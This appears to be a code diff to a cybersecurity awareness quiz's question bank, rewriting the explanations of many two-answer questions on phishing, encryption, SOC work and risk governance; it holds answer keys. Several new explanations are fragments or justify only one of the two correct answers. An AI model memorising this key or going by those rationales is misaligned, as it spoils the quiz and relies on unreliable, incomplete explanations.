@@ -21641,28 +21641,28 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3001, rank: 0, role: "generalist", type: "multiple-select", topic: "Strong Password Habits (Select Two)", difficulty: "BEGINNER",
     q: "Which TWO habits make an account password stronger?",
     options: ["Use a different password for every account","Use a long passphrase made of several unrelated words, as a rule","Reuse one complex password on all sites","Share the password with a colleague who might need it","Keep the password on a sticky note on the monitor"],
-    correct: [0, 1], why: "Length and uniqueness stop guessing and credential reuse attacks.",
+    correct: [0, 1], why: "A long passphrase is hard to guess or crack.",
     hint: "Long and unique."
   },
   {
     id: 3002, rank: 0, role: "generalist", type: "multiple-select", topic: "Phishing Warning Signs", difficulty: "BEGINNER",
     q: "Which TWO features of an email are warning signs of phishing?",
     options: ["It is longer than the emails you usually get, under typical conditions","The sender address does not match the organisation it claims to be from","It arrived early in the morning","It urgently demands that you click a link and confirm your login details, as a rule","It includes a standard email signature, as is common in many organisations"],
-    correct: [1, 3], why: "Mismatched senders and pressure to enter credentials are classic phishing signs.",
+    correct: [1, 3], why: "A sender address that does not match the organisation it claims to be from.",
     hint: "Sender and urgency."
   },
   {
     id: 3003, rank: 0, role: "generalist", type: "multiple-select", topic: "Confidentiality Controls", difficulty: "BEGINNER",
     q: "Which TWO controls mainly protect confidentiality?",
     options: ["Setting permissions so only approved staff can read a folder","Checking file hashes after a download","Running nightly backups of the server","Installing a second power supply in the server, as a general rule","Encrypting files stored on a laptop, in most environments"],
-    correct: [0, 4], why: "Encryption and access permissions limit who can read data; backups and redundancy support availability, hashes support integrity.",
+    correct: [0, 4], why: "Encryption and permissions both limit who can read data.",
     hint: "Who can read it."
   },
   {
     id: 3004, rank: 0, role: "generalist", type: "multiple-select", topic: "Public Wi-Fi Safety", difficulty: "BEGINNER",
     q: "Which TWO actions are sensible when using public Wi-Fi?",
     options: ["Connect automatically to any open network with a familiar name, as a rule","Share your folders so colleagues can reach files, in most environments","Turn off the device firewall to improve speed, although exceptions can occur","Avoid logging in to sensitive accounts unless the connection is protected, as a rule","Use a trusted VPN for work traffic"],
-    correct: [3, 4], why: "A VPN and caution protect traffic on untrusted networks.",
+    correct: [3, 4], why: "A trusted VPN protects traffic on an untrusted network.",
     hint: "Untrusted network."
   },
   {
@@ -21676,35 +21676,35 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3006, rank: 0, role: "generalist", type: "multiple-select", topic: "Malware Categories", difficulty: "BEGINNER",
     q: "Which TWO are types of malware?",
     options: ["Ransomware, in practice","A scheduled backup agent","Spyware, in practice","Disk encryption software","A password manager"],
-    correct: [0, 2], why: "Ransomware and spyware are malicious software; the others are legitimate tools.",
+    correct: [0, 2], why: "Ransomware and spyware are malicious software designed to harm or spy on users.",
     hint: "Harmful software."
   },
   {
     id: 3007, rank: 0, role: "generalist", type: "multiple-select", topic: "Physical Security Controls", difficulty: "BEGINNER",
     q: "Which TWO are physical security controls?",
     options: ["Antivirus signature updates, as a rule","Email attachment filtering, as a rule","A visitor sign-in log at reception, as a rule","Password complexity rules, as a rule","Badge readers on office doors"],
-    correct: [2, 4], why: "Physical controls limit and record access to premises.",
+    correct: [2, 4], why: "Badge readers and visitor logs control and record who enters premises.",
     hint: "Doors and visitors."
   },
   {
     id: 3008, rank: 0, role: "generalist", type: "multiple-select", topic: "After Clicking a Bad Link", difficulty: "BEGINNER",
     q: "You think you clicked a malicious link. Which TWO actions are most appropriate?",
     options: ["Report it to the IT or security team straight away","Delete the email and tell nobody","Restart the computer repeatedly until the pop-ups stop","Disconnect the device from the network if told to or if you cannot reach help","Forward the email to colleagues and ask what they think, in most organisations"],
-    correct: [0, 3], why: "Quick reporting and limiting spread help responders contain the problem.",
+    correct: [0, 3], why: "Reporting quickly lets responders contain the problem.",
     hint: "Report and limit."
   },
   {
     id: 3009, rank: 0, role: "generalist", type: "multiple-select", topic: "Confidential Data Examples", difficulty: "BEGINNER",
     q: "Which TWO items are most likely to be classed as confidential?",
     options: ["Opening hours shown on the website","A published press release","Unpublished financial results","Customer personal records, as a rule","A public job advert, in most cases"],
-    correct: [2, 3], why: "Confidential data would cause harm if disclosed; public material would not.",
+    correct: [2, 3], why: "Customer personal records and unpublished financial results would cause harm if disclosed.",
     hint: "Not public."
   },
   {
     id: 3010, rank: 0, role: "generalist", type: "multiple-select", topic: "Something You Have", difficulty: "BEGINNER",
     q: "Which TWO are examples of 'something you have' for authentication?",
     options: ["The name of your first school, in most cases","A hardware security key, in most environments","A code from an authenticator app on your phone","A PIN you remember","A password you type, although exceptions can occur"],
-    correct: [1, 2], why: "Possession factors are physical or device based; the others are knowledge factors.",
+    correct: [1, 2], why: "A hardware key and a code from an authenticator app are items you possess.",
     hint: "Held, not remembered."
   },
   {
@@ -21718,7 +21718,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3012, rank: 0, role: "generalist", type: "multiple-select", topic: "Found USB Drive (Select Two)", difficulty: "BEGINNER",
     q: "You find an unknown USB drive in the car park. Which TWO actions are best?",
     options: ["Plug it into your work PC because antivirus is installed","Do not plug it into any computer","Plug it into a spare personal laptop to see what is on it","Hand it to security or IT","Plug it in only if it has a company logo"],
-    correct: [1, 3], why: "Unknown media can carry malware; security teams can handle it safely.",
+    correct: [1, 3], why: "Unknown USB media can carry malware.",
     hint: "Do not plug in."
   },
   {
@@ -21732,7 +21732,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3014, rank: 0, role: "generalist", type: "multiple-select", topic: "Safe Software Downloads", difficulty: "BEGINNER",
     q: "Which TWO steps help you download software safely?",
     options: ["Get it from the official vendor site, in most cases","Turn off antivirus to speed up installation, as a rule","Check the signature or checksum when one is published","Choose a cracked version to avoid paying","Use the first sponsored search result without checking"],
-    correct: [0, 2], why: "Official sources and integrity checks reduce the risk of tampered software.",
+    correct: [0, 2], why: "The official vendor site is the most trustworthy source.",
     hint: "Official and verified."
   },
   {
@@ -21746,7 +21746,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3016, rank: 1, role: "generalist", type: "multiple-select", topic: "Encryption Types", difficulty: "INTERMEDIATE",
     q: "Which TWO statements about encryption are correct?",
     options: ["Symmetric encryption requires a public and private key pair","Encryption output can always be read without a key","Asymmetric encryption uses a related public and private key pair, as a rule","Asymmetric encryption relies on one shared secret key, as a rule","Symmetric encryption uses the same key to encrypt and decrypt"],
-    correct: [2, 4], why: "Symmetric uses one shared key; asymmetric uses a key pair.",
+    correct: [2, 4], why: "Symmetric encryption uses one shared key.",
     hint: "Same key versus pair."
   },
   {
@@ -21760,7 +21760,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3018, rank: 1, role: "generalist", type: "multiple-select", topic: "Firewall Facts", difficulty: "INTERMEDIATE",
     q: "Which TWO statements about firewalls are correct?",
     options: ["A firewall removes the need to patch systems, as a general rule","A host firewall filters traffic for a single device","A firewall removes malware inside traffic it allows, as a rule","A firewall encrypts all traffic it passes, as a general rule","A network firewall can filter traffic between network segments"],
-    correct: [1, 4], why: "Firewalls filter by rules; they do not clean allowed content or replace patching.",
+    correct: [1, 4], why: "A host firewall filters traffic for one device.",
     hint: "Rules not cleaning."
   },
   {
@@ -21774,42 +21774,42 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3020, rank: 1, role: "generalist", type: "multiple-select", topic: "Authentication and Authorisation", difficulty: "INTERMEDIATE",
     q: "Authentication and Authorisation: Which TWO statements are correct?",
     options: ["Authorisation checks the password, as a general rule","They mean the same thing, although exceptions can occur","Authorisation decides what an authenticated user may do, as a rule","Authentication verifies who a user is","Authentication assigns file permissions"],
-    correct: [2, 3], why: "Authentication proves identity; authorisation grants permissions.",
+    correct: [2, 3], why: "Authentication proves who a user is and authorisation decides what that user may do.",
     hint: "Who versus what."
   },
   {
     id: 3021, rank: 1, role: "generalist", type: "multiple-select", topic: "Access Control Models", difficulty: "INTERMEDIATE",
     q: "Which TWO statements about access control models are correct?",
     options: ["Discretionary access control uses security labels set by the system only","Role-based access control applies only to administrators, in most cases","In mandatory access control owners freely change permissions, as a general rule","Role-based access control grants permissions through job roles, as a rule","In discretionary access control the owner decides who may access a resource"],
-    correct: [3, 4], why: "RBAC maps rights to roles; DAC lets owners decide.",
+    correct: [3, 4], why: "Role-based access control grants permissions through roles.",
     hint: "Role and owner."
   },
   {
     id: 3022, rank: 1, role: "generalist", type: "multiple-select", topic: "Incident Response Phases (Select Two)", difficulty: "INTERMEDIATE",
     q: "Which TWO are recognised phases of incident response?",
     options: ["Retaliation, in practice","Preparation","Post-incident activity","Procurement, as a rule","Marketing review"],
-    correct: [1, 2], why: "Recognised models include preparation, detection and analysis, containment, eradication and recovery, and post-incident activity.",
+    correct: [1, 2], why: "Preparation and post-incident activity are recognised phases of the response lifecycle.",
     hint: "Lifecycle names."
   },
   {
     id: 3023, rank: 1, role: "generalist", type: "multiple-select", topic: "Common Ports", difficulty: "INTERMEDIATE",
     q: "Which TWO port statements are correct?",
     options: ["RDP commonly uses TCP port 22","HTTPS commonly uses TCP port 443","DNS commonly uses TCP port 25","SSH commonly uses TCP port 22","HTTP commonly uses TCP port 443, as a rule"],
-    correct: [1, 3], why: "443 is HTTPS and 22 is SSH.",
+    correct: [1, 3], why: "HTTPS commonly uses TCP port 443 and SSH uses TCP port 22.",
     hint: "Know the basics."
   },
   {
     id: 3024, rank: 1, role: "generalist", type: "multiple-select", topic: "Vulnerability Management Steps", difficulty: "INTERMEDIATE",
     q: "Which TWO are good vulnerability management practices?",
     options: ["Scan once a year and ignore the results","Verify that a patch actually fixed the issue","Close tickets without any follow-up check, as a rule","Patch only systems whose users complain","Prioritise fixes by severity and exposure"],
-    correct: [1, 4], why: "Risk-based priority and verification make the process effective.",
+    correct: [1, 4], why: "Ranking fixes by severity and exposure focuses effort.",
     hint: "Priority and proof."
   },
   {
     id: 3025, rank: 1, role: "generalist", type: "multiple-select", topic: "Zero Trust Principles", difficulty: "INTERMEDIATE",
     q: "Which TWO are principles of zero trust?",
     options: ["Verify each request explicitly, as a general rule","Rely on the perimeter as the only defence","Give every administrator permanent access, as a rule","Assume a breach could already have happened","Trust devices on the internal network by default"],
-    correct: [0, 3], why: "Zero trust avoids implicit trust based on location.",
+    correct: [0, 3], why: "Zero trust verifies each request explicitly.",
     hint: "Never implicit."
   },
   {
@@ -21823,7 +21823,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3027, rank: 1, role: "generalist", type: "multiple-select", topic: "Log Basics", difficulty: "INTERMEDIATE",
     q: "Which TWO are good logging practices?",
     options: ["Record who did what and when","Keep logs only on the system being monitored","Allow every user to edit log files, in most cases","Write passwords into logs for troubleshooting","Protect logs from tampering, as a general rule"],
-    correct: [0, 4], why: "Logs need useful content and integrity.",
+    correct: [0, 4], why: "Good logs record who did what and when, and are protected from tampering so they can be trusted.",
     hint: "Useful and trusted."
   },
   {
@@ -21837,14 +21837,14 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3029, rank: 1, role: "generalist", type: "multiple-select", topic: "DDoS Facts", difficulty: "INTERMEDIATE",
     q: "Which TWO statements about DDoS attacks are correct?",
     options: ["They often use many compromised devices at once, in most cases","They aim to exhaust a service's capacity so it becomes unavailable","They are designed to quietly steal data","They always encrypt files and demand payment, in many situations","They require physical access to the server"],
-    correct: [0, 1], why: "DDoS targets availability using distributed traffic.",
+    correct: [0, 1], why: "A DDoS attack tries to exhaust a service's capacity.",
     hint: "Availability."
   },
   {
     id: 3030, rank: 1, role: "generalist", type: "multiple-select", topic: "Email Authentication (Select Two)", difficulty: "INTERMEDIATE",
     q: "Which TWO statements about email authentication are correct?",
     options: ["DKIM filters spam based only on sender IP reputation","DMARC encrypts the message body, as a general rule","SPF lists servers allowed to send mail for a domain","SPF encrypts attachments, under typical conditions","DKIM adds a signature that receivers can verify"],
-    correct: [2, 4], why: "SPF authorises senders and DKIM signs messages.",
+    correct: [2, 4], why: "SPF lists the servers allowed to send mail for a domain.",
     hint: "Sender list and signature."
   },
   {
@@ -21852,7 +21852,7 @@ window.CYBERQUIZ_QUESTIONS = [
     exhibit: "From: IT Support <helpdesk@company.example>\nReply-To: helpdesk@c0mpany-support.example\nAuthentication-Results: spf=fail dkim=none\nSubject: Password expires today",
     q: "Which TWO observations in this email header suggest the message is spoofed?",
     options: ["The header lists a MIME version, as a general rule","The SPF check failed, under typical conditions","The header includes a Date field","The message has a Subject line, as a general rule","The Reply-To domain differs from the From domain"],
-    correct: [1, 4], why: "A failed SPF check and a mismatched Reply-To are strong spoofing clues.",
+    correct: [1, 4], why: "A failed SPF check and a Reply-To address on a different lookalike domain suggest the message is spoofed.",
     hint: "Authentication and Reply-To."
   },
   {
@@ -21866,42 +21866,42 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3033, rank: 2, role: "generalist", type: "multiple-select", topic: "STRIDE Mapping", difficulty: "ADVANCED",
     q: "Which TWO STRIDE mappings are correct?",
     options: ["Tampering relates to integrity, in practice","Denial of service relates to authentication","Repudiation relates to confidentiality, as a rule","Information disclosure relates to availability","Spoofing relates to authentication"],
-    correct: [0, 4], why: "STRIDE maps spoofing to authentication and tampering to integrity.",
+    correct: [0, 4], why: "Spoofing violates authentication and tampering violates integrity.",
     hint: "Threat to property."
   },
   {
     id: 3034, rank: 2, role: "generalist", type: "multiple-select", topic: "RTO and RPO (Select Two)", difficulty: "ADVANCED",
     q: "RTO and RPO (Select Two): Which TWO statements are correct?",
     options: ["RPO is the time taken to detect an attack","RPO is the maximum acceptable amount of data loss measured in time","RTO is the target time within which a service should be restored","RTO and RPO both measure budget","RTO is the amount of data that may be lost, although exceptions can occur"],
-    correct: [1, 2], why: "RTO concerns time to recover and RPO concerns data loss.",
+    correct: [1, 2], why: "RTO is the target time to restore a service and RPO is the maximum acceptable data loss measured in time.",
     hint: "Time and data."
   },
   {
     id: 3035, rank: 2, role: "generalist", type: "multiple-select", topic: "Segmentation Benefits", difficulty: "ADVANCED",
     q: "Which TWO are benefits of network segmentation?",
     options: ["It encrypts all traffic automatically","It removes the need to patch systems, in most cases","It limits lateral movement after a compromise","It guarantees a breach cannot happen","It can reduce the scope of compliance assessments"],
-    correct: [2, 4], why: "Segmentation contains incidents and narrows audit scope.",
+    correct: [2, 4], why: "Segmentation limits lateral movement.",
     hint: "Contain and scope."
   },
   {
     id: 3036, rank: 2, role: "generalist", type: "multiple-select", topic: "Reading CVSS", difficulty: "ADVANCED",
     q: "Which TWO statements about CVSS are correct?",
     options: ["The base score describes intrinsic severity","A score of 10 means the flaw is already being exploited, as a rule","The base score automatically includes your business context","Being on a known-exploited list should raise remediation urgency","A low score means a flaw can be ignored forever, in practice"],
-    correct: [0, 3], why: "CVSS is severity; exploitation evidence and context affect priority.",
+    correct: [0, 3], why: "The base score describes intrinsic severity.",
     hint: "Severity is not priority."
   },
   {
     id: 3037, rank: 2, role: "generalist", type: "multiple-select", topic: "Secure Remote Access (Select Two)", difficulty: "ADVANCED",
     q: "Which TWO controls improve secure remote access?",
     options: ["Require MFA for VPN sign-in","Expose remote desktop directly to the internet","Check device health before granting access","Disable logging to reduce storage, as a rule","Allow shared accounts for contractors"],
-    correct: [0, 2], why: "MFA and device posture checks reduce unauthorised access.",
+    correct: [0, 2], why: "MFA on VPN sign-in and a device health check reduce unauthorised access.",
     hint: "User and device."
   },
   {
     id: 3038, rank: 2, role: "generalist", type: "multiple-select", topic: "DLP Capabilities", difficulty: "ADVANCED",
     q: "Which TWO things can data loss prevention tools do?",
     options: ["Guarantee insiders cannot leak data, in many situations","Patch vulnerable software, as is common in many organisations","Detect sensitive data patterns in outbound email, as a rule","Block uploads of sensitive files to unapproved services","Replace the need for encryption"],
-    correct: [2, 3], why: "DLP monitors and restricts data movement but is not a complete defence.",
+    correct: [2, 3], why: "DLP can detect sensitive data patterns in outbound email and block uploads to unapproved services.",
     hint: "Watch data leaving."
   },
   {
@@ -21915,7 +21915,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3040, rank: 2, role: "generalist", type: "multiple-select", topic: "Ransomware Resilience", difficulty: "ADVANCED",
     q: "Which TWO measures best improve resilience against ransomware?",
     options: ["Keep offline or immutable backups","Patch internet-facing systems promptly","Disable backups to save storage","Allow macros from every sender","Plan to pay quickly rather than prepare"],
-    correct: [0, 1], why: "Recoverable backups and fewer exposed flaws reduce impact.",
+    correct: [0, 1], why: "Offline or immutable backups allow recovery.",
     hint: "Recover and reduce."
   },
   {
@@ -21930,14 +21930,14 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3042, rank: 2, role: "generalist", type: "multiple-select", topic: "Awareness Programme Signals", difficulty: "ADVANCED",
     q: "Which TWO results suggest a phishing awareness programme is working?",
     options: ["More staff report simulated phishing emails","Fewer staff attend sessions, as a rule","Training emails are sent more often","The click rate on simulations rises","Time to report suspicious messages falls"],
-    correct: [0, 4], why: "Reporting behaviour improving is a positive signal.",
+    correct: [0, 4], why: "More staff reporting simulated phishing.",
     hint: "Reporting."
   },
   {
     id: 3043, rank: 2, role: "generalist", type: "multiple-select", topic: "Mobile Device Management (Select Two)", difficulty: "ADVANCED",
     q: "Which TWO capabilities does mobile device management typically provide?",
     options: ["Guarantee apps contain no flaws, as a rule","Replace the need for user training","Remotely wipe a lost company device","Enforce screen lock and device encryption, as a rule","Block all network traffic by default"],
-    correct: [2, 3], why: "MDM applies policy and supports remote wipe.",
+    correct: [2, 3], why: "MDM can enforce a screen lock and encryption.",
     hint: "Policy and wipe."
   },
   {
@@ -21973,14 +21973,14 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3048, rank: 3, role: "generalist", type: "multiple-select", topic: "Key Management Practice", difficulty: "EXPERT",
     q: "Which TWO are good key management practices?",
     options: ["Store keys separately from the data they protect","Hard-code keys in application source, as a rule","Rotate keys and be able to revoke them, as a rule","Email keys to developers for convenience","Use one key for every system"],
-    correct: [0, 2], why: "Separation and lifecycle control limit damage.",
+    correct: [0, 2], why: "Keeping keys apart from the data they protect, and rotating or revoking them, limits damage if a key leaks.",
     hint: "Separate and rotate."
   },
   {
     id: 3049, rank: 3, role: "generalist", type: "multiple-select", topic: "Zero-Day Interim Controls", difficulty: "EXPERT",
     q: "A critical flaw has no patch yet. Which TWO are sensible interim actions?",
     options: ["Turn off logging to avoid noise","Increase monitoring for signs of exploitation, in most organisations","Publish exploit details to pressure the vendor, in most environments","Wait silently for the vendor with no action, as is common in many organisations","Apply compensating controls such as virtual patching or restricted access"],
-    correct: [1, 4], why: "Reduce exposure and watch closely until a fix exists.",
+    correct: [1, 4], why: "Compensating controls such as virtual patching or restricted access.",
     hint: "Reduce and watch."
   },
   {
@@ -22073,21 +22073,21 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3062, rank: 4, role: "generalist", type: "multiple-select", topic: "Board Reporting (Select Two)", difficulty: "EXPERT",
     q: "Which TWO make a security report to the board more useful?",
     options: ["Use technical acronyms throughout","Report only good news, in most environments","Show trends against the agreed risk appetite","Describe risk in business terms","Include raw log volumes"],
-    correct: [2, 3], why: "Boards need decisions framed around risk and appetite.",
+    correct: [2, 3], why: "Boards need risk described in business terms.",
     hint: "Business terms."
   },
   {
     id: 3063, rank: 4, role: "generalist", type: "multiple-select", topic: "Zero Trust Rollout", difficulty: "EXPERT",
     q: "Which TWO are sensible steps in a zero trust migration?",
     options: ["Roll out in stages and measure results, as a rule","Replace everything in one big-bang change, as a rule","Remove monitoring to cut cost","Trust the internal network until the end","Start with identity and critical applications"],
-    correct: [0, 4], why: "Incremental risk-led change is more realistic.",
+    correct: [0, 4], why: "Starting with identity and critical applications and rolling out in measured stages is realistic.",
     hint: "Incremental."
   },
   {
     id: 3064, rank: 4, role: "generalist", type: "multiple-select", topic: "Acquisition Security", difficulty: "EXPERT",
     q: "Which TWO actions reduce risk when acquiring a company?",
     options: ["Perform security due diligence before closing","Connect the networks immediately, although exceptions can occur","Segment and monitor the acquired network before full integration","Reuse the acquired company's admin passwords","Skip assessment to save time, under typical conditions in practice"],
-    correct: [0, 2], why: "Understand and contain inherited risk.",
+    correct: [0, 2], why: "Due diligence before closing, and segmenting.",
     hint: "Assess then integrate."
   },
   {
@@ -22101,7 +22101,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3066, rank: 4, role: "generalist", type: "multiple-select", topic: "Generative AI Risks", difficulty: "EXPERT",
     q: "Which TWO are real risks of using generative AI services with company data?",
     options: ["AI services are exempt from data protection rules","Prompts are always deleted instantly with no retention","Training data or retrieved content can be poisoned, as a rule","Only external attackers can misuse the tool","Sensitive data may leak through prompts"],
-    correct: [2, 4], why: "AI use needs data governance and input controls.",
+    correct: [2, 4], why: "Sensitive data can leak through prompts, and training or retrieved content can be poisoned.",
     hint: "Data and poisoning."
   },
   {
@@ -22122,14 +22122,14 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3069, rank: 4, role: "generalist", type: "multiple-select", topic: "Outcome-Based Risk Indicators", difficulty: "EXPERT",
     q: "Which TWO are better indicators of risk reduction than activity counts?",
     options: ["Number of awareness emails sent, as a general rule","Time that critical vulnerabilities stay open","Number of tools purchased, in most organisations","Percentage of critical systems with tested recovery","Count of security meetings held, as a general rule"],
-    correct: [1, 3], why: "Outcomes show real risk change.",
+    correct: [1, 3], why: "How long critical vulnerabilities stay open.",
     hint: "Outcomes."
   },
   {
     id: 3070, rank: 4, role: "generalist", type: "multiple-select", topic: "Cyber Insurance Realities", difficulty: "EXPERT",
     q: "Cyber Insurance Realities: Which TWO statements about cyber insurance are correct?",
     options: ["Policies contain exclusions that should be reviewed","Payout is guaranteed whatever the controls","Cover is identical across all insurers","Insurers often require evidence of controls such as MFA and backups","Insurance removes the need for incident response"],
-    correct: [0, 3], why: "Insurance transfers some loss but has conditions.",
+    correct: [0, 3], why: "Insurers often require evidence of controls such as MFA and backups, and policies contain exclusions worth reviewing.",
     hint: "Read conditions."
   },
   {
@@ -22143,21 +22143,21 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3072, rank: 4, role: "generalist", type: "multiple-select", topic: "Documented Risk Acceptance", difficulty: "EXPERT",
     q: "Which TWO elements belong in a formal risk acceptance?",
     options: ["A named accountable owner","Approval by the person who raised the risk only","An open-ended approval with no review","Anonymous sign-off, under typical conditions","A time-limited review date, in most organisations"],
-    correct: [0, 4], why: "Acceptance needs ownership and review.",
+    correct: [0, 4], why: "A named accountable owner and a time-limited review date make acceptance a real decision.",
     hint: "Owner and date."
   },
   {
     id: 3073, rank: 4, role: "generalist", type: "multiple-select", topic: "Supplier Concentration", difficulty: "EXPERT",
     q: "Which TWO actions manage critical supplier concentration risk?",
     options: ["Hide dependencies from leadership, as a rule","Assume contracts remove operational risk","Add suppliers without checking overlap","Test exit and recovery plans, as a general rule","Map dependencies on critical suppliers"],
-    correct: [3, 4], why: "Visibility and tested exits reduce impact.",
+    correct: [3, 4], why: "Mapping dependencies on critical suppliers and testing exit and recovery plans reveals real concentration risk.",
     hint: "Map and test."
   },
   {
     id: 3074, rank: 4, role: "generalist", type: "multiple-select", topic: "Crisis Decision Rights", difficulty: "EXPERT",
     q: "Which TWO practices help leaders in a major cyber crisis?",
     options: ["Require every leader to approve every action, as a rule","Agree decision rights before an incident","Decide who decides during the incident","Avoid logging decisions to reduce liability","Record key decisions and rationale, as a rule"],
-    correct: [1, 4], why: "Clear authority and records speed response and review.",
+    correct: [1, 4], why: "Agreeing who decides before an incident.",
     hint: "Pre-agreed."
   },
   {
@@ -22171,7 +22171,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3076, rank: 0, role: "soc", type: "multiple-select", topic: "Tier 1 Analyst Duties", difficulty: "BEGINNER",
     q: "Which TWO tasks are typical for a Tier 1 SOC analyst?",
     options: ["Approve the annual security budget, as a rule","Escalate suspected incidents with notes","Monitor alerts and perform initial triage","Design the company network architecture","Negotiate the cyber insurance policy"],
-    correct: [1, 2], why: "Tier 1 triages and escalates.",
+    correct: [1, 2], why: "A Tier 1 analyst monitors alerts, performs initial triage.",
     hint: "First line."
   },
   {
@@ -22193,7 +22193,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3079, rank: 0, role: "soc", type: "multiple-select", topic: "False Positive Examples", difficulty: "BEGINNER",
     q: "Which TWO are examples of false positives?",
     options: ["An alert triggered by a nightly backup copying many files","A confirmed ransomware infection, in most environments","A stolen password used successfully, as a general rule","An alert fired by an approved vulnerability scan, as a rule","A real intrusion that produced no alert"],
-    correct: [0, 3], why: "False positives alert on harmless activity.",
+    correct: [0, 3], why: "An approved vulnerability scan and a nightly backup are legitimate activity that rules flag by mistake.",
     hint: "Harmless but flagged."
   },
   {
@@ -22207,21 +22207,21 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3081, rank: 0, role: "soc", type: "multiple-select", topic: "SIEM Purpose", difficulty: "BEGINNER",
     q: "Which TWO things does a SIEM commonly do?",
     options: ["Encrypt every disk, under typical conditions","Patch operating systems, in many situations","Replace all other security tools, as a rule","Support searching and alerting on events","Collect and correlate logs from many sources, as a rule"],
-    correct: [3, 4], why: "SIEMs centralise and analyse log data.",
+    correct: [3, 4], why: "A SIEM collects and correlates logs from many sources.",
     hint: "Central logs."
   },
   {
     id: 3082, rank: 0, role: "soc", type: "multiple-select", topic: "Good Ticket Notes", difficulty: "BEGINNER",
     q: "Which TWO should be recorded in an incident ticket?",
     options: ["Nothing until the incident is closed","The actions taken and by whom","Only the final outcome, as a rule","A timeline of events, as a general rule","Personal opinions about colleagues"],
-    correct: [1, 3], why: "Tickets must capture what happened and what was done.",
+    correct: [1, 3], why: "A timeline and the actions taken, with who took them.",
     hint: "Time and actions."
   },
   {
     id: 3083, rank: 0, role: "soc", type: "multiple-select", topic: "Handling a Reported Phish", difficulty: "BEGINNER",
     q: "Which TWO are safe steps when investigating a reported phishing email?",
     options: ["Reply to the sender asking if it is malicious, as a rule","Click the link on your own workstation","Check the link in a sandbox or reputation service","Forward it to the whole company to warn them","Examine the headers and sender details"],
-    correct: [2, 4], why: "Analyse safely without engaging the attacker.",
+    correct: [2, 4], why: "Examining headers and sender details, and checking the link in a sandbox or reputation service, analyses the email without engaging the attacker.",
     hint: "Analyse safely."
   },
   {
@@ -22236,14 +22236,14 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3085, rank: 0, role: "soc", type: "multiple-select", topic: "Severity Factors", difficulty: "BEGINNER",
     q: "Which TWO factors influence alert severity?",
     options: ["Sensitivity of the data involved","Length of the analyst's shift","Criticality of the affected asset","Colour of the dashboard widget","Number of tickets closed that day, as a rule"],
-    correct: [0, 2], why: "Severity depends on impact and exposure.",
+    correct: [0, 2], why: "Severity depends on the importance of the affected asset.",
     hint: "Impact."
   },
   {
     id: 3086, rank: 0, role: "soc", type: "multiple-select", topic: "Evidence Handling Basics", difficulty: "BEGINNER",
     q: "Which TWO practices keep evidence trustworthy?",
     options: ["Share evidence over open chat, as a rule","Delete the original after copying","Use hashes to show a file has not changed","Record who handled it and when","Edit the original file to add notes"],
-    correct: [2, 3], why: "Chain of custody and integrity checks protect evidence.",
+    correct: [2, 3], why: "Recording who handled evidence and when keeps the chain of custody.",
     hint: "Custody and hash."
   },
   {
@@ -22257,7 +22257,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3088, rank: 0, role: "soc", type: "multiple-select", topic: "Beaconing Clues", difficulty: "BEGINNER",
     q: "Which TWO network patterns suggest beaconing?",
     options: ["Small outbound requests of similar size, as a general rule","A single visit to a news website, in most organisations","Daily connections to the corporate mail server","One large download from the operating system update server, as a rule","Connections at regular intervals to a rare domain, as a rule"],
-    correct: [0, 4], why: "Beacons call out periodically in a steady pattern.",
+    correct: [0, 4], why: "Connections at regular intervals to a rare domain.",
     hint: "Regular and small."
   },
   {
@@ -22271,21 +22271,21 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3090, rank: 0, role: "soc", type: "multiple-select", topic: "When to Escalate", difficulty: "BEGINNER",
     q: "Which TWO situations justify escalation?",
     options: ["Evidence of data being sent out of the network","Confirmed compromise of a critical server","A single failed login by a known user, as a rule","A routine approved scan, in most organisations","A user asking how to reset a password, as a rule"],
-    correct: [0, 1], why: "Serious confirmed impact needs senior response.",
+    correct: [0, 1], why: "Confirmed compromise of a critical server and evidence of data leaving the network need senior response.",
     hint: "Confirmed impact."
   },
   {
     id: 3091, rank: 1, role: "soc", type: "multiple-select", topic: "ATT&CK Basics", difficulty: "INTERMEDIATE",
     q: "Which TWO statements about MITRE ATT&CK are correct?",
     options: ["Techniques are the goals and tactics are the tools","Techniques describe how a goal may be achieved","Tactics describe an attacker's goals, as a general rule","It lists only vulnerabilities","It is a patch management product"],
-    correct: [1, 2], why: "ATT&CK organises behaviour into tactics and techniques.",
+    correct: [1, 2], why: "Tactics describe an attacker's goals.",
     hint: "Why and how."
   },
   {
     id: 3092, rank: 1, role: "soc", type: "multiple-select", topic: "Playbook Benefits", difficulty: "INTERMEDIATE",
     q: "Which TWO are benefits of incident playbooks?",
     options: ["They remove the need for judgement","They replace logging, in most cases","Faster training of new staff","Consistent responses between analysts","They guarantee no incidents occur"],
-    correct: [2, 3], why: "Playbooks standardise common actions.",
+    correct: [2, 3], why: "Playbooks give consistent responses between analysts.",
     hint: "Consistency."
   },
   {
@@ -22307,14 +22307,14 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3095, rank: 1, role: "soc", type: "multiple-select", topic: "Using Threat Intelligence", difficulty: "INTERMEDIATE",
     q: "Which TWO practices make threat intelligence more useful?",
     options: ["Check indicators for age before blocking widely","Treat all feeds as equally reliable, in most cases","Add context such as source and confidence","Ignore the expiry of indicators, as a rule","Block every indicator without review"],
-    correct: [0, 2], why: "Context and freshness prevent bad blocks.",
+    correct: [0, 2], why: "Adding context such as source and confidence.",
     hint: "Context."
   },
   {
